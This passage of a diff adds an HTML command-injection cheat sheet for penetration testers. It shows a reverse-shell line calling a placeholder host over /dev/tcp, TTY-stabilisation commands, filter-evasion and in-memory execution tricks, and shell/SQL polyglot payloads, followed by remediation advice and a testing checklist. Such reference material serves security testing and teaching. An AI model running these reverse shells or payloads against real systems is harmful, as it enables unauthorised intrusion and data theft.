+<span class="c-cmt"># Dikline -- tiny rev shell, then read its output in the same session</span>
+(sh)0&gt;/dev/tcp/IP/443
+exec &gt;&amp;0</code></pre>
+<p>The first shell is usually dumb (no job control, no arrow keys). Upgrade it to a real TTY:</p>
+<pre><code>python3 -c 'import pty;pty.spawn("/bin/bash")'   <span class="c-cmt"># then Ctrl-Z</span>
+stty raw -echo; fg                               <span class="c-cmt"># then Enter, Enter</span>
+export TERM=xterm                                <span class="c-cmt"># fixes clear / less / vim</span></code></pre>
+<p>Alternatives: <code>socat</code> for a fully interactive PTY, <code>script /dev/null -c bash</code>, or
+<code>pwncat-cs</code> which stabilizes for you. Cheat sheet: <a href="https://www.revshells.com">revshells.com</a>.</p>
+
+<h1 id="restricted-env">Restricted &amp; minimal environments</h1>
+<p>When the shell, the filesystem or the character budget is locked down, a few specialised techniques still
+get you execution:</p>
+<ul>
+<li><strong>Ultra-short RCE</strong> (Orange Tsai): with only 4–5 usable characters, <code>&gt;</code>-redirects create files whose <em>names</em> spell a command; shell globbing and <code>ls -t</code> ordering assemble it, then <code>sh *</code> runs it. For tiny length limits.</li>
+<li><strong>Bashfuscator</strong>: auto-obfuscates a whole command into a functionally identical but filter-resistant form — <code>./bashfuscator -c 'cat /etc/passwd'</code>.</li>
+<li><strong>Read-only / noexec FS</strong>: can't drop and run a binary? Execute straight from memory with <strong>DDexec</strong> / <code>memfd_create</code>, so nothing touches disk.</li>
+<li><strong>Distroless / no shell</strong>: no <code>/bin/sh</code> present — pivot through an installed interpreter (<code>python</code>, <code>perl</code>, <code>node</code>) or a living-off-the-land binary that's already there.</li>
+</ul>
+
+<h1 id="polyglots">Polyglots</h1>
+<p>When your input may land in several parsing contexts (shell, SQL, a template) and you don't know which,
+a polyglot fires in more than one. The sleep makes the hit measurable.</p>
+<pre><code>1;sleep${IFS}9;#${IFS}';sleep${IFS}9;#${IFS}";sleep${IFS}9;#${IFS}
+
+/*$(sleep 5)`sleep 5``*/-sleep(5)-'/*$(sleep 5)`sleep 5` #*/-sleep(5)||'"||sleep(5)||"/*`*/</code></pre>
+
+<h1 id="remediation">Remediation</h1>
+<ul>
+<li><strong>Don't call the shell.</strong> Use an API that takes an argument array and no shell — <code>execFile</code>/<code>spawn</code> (Node), <code>subprocess.run([...])</code> without <code>shell=True</code> (Python), <code>ProcessBuilder</code> with a list (Java).</li>
+<li><strong>Allowlist</strong> the input: accept only known-good values, or enforce numeric / strict alphanumeric with no whitespace or syntax characters.</li>
+<li><strong>Never</strong> rely on escaping shell metacharacters as the only defence — it's error-prone and bypassable.</li>
+<li><strong>Least privilege</strong>: run the process as a low-rights user, and <strong>restrict outbound egress</strong> so blind OOB channels have nowhere to call.</li>
+</ul>
+
+<h1 id="checklist">Testing checklist</h1>
+<ul>
+<li>Map inputs that could reach the OS; fuzz the common parameter names.</li>
+<li>Try each separator (<code>; &amp; &amp;&amp; | ||</code>, <code>%0a</code>, <code>`cmd`</code>, <code>$(cmd)</code>); close a quote first if you're inside one.</li>
+<li>No output? Walk the channels: time-based → file redirect → out-of-band DNS/HTTP.</li>
+<li>Separator or keyword blocked? Apply the bypass classes (spaces, quotes/backslashes, wildcards, encoding), then fuzz to find what passes.</li>
+<li>No shell? Check for <strong>argument injection</strong> on the underlying binary.</li>
+<li>Right stack? Test the Node (<code>7*7</code>) and PHP (<code>disable_functions</code>) specifics.</li>
+<li>Confirm identity/context, then land a reverse shell and stabilize the TTY.</li>
+<li>Consider second-order: does the input get stored and executed later elsewhere?</li>
+</ul>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='cmdi-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
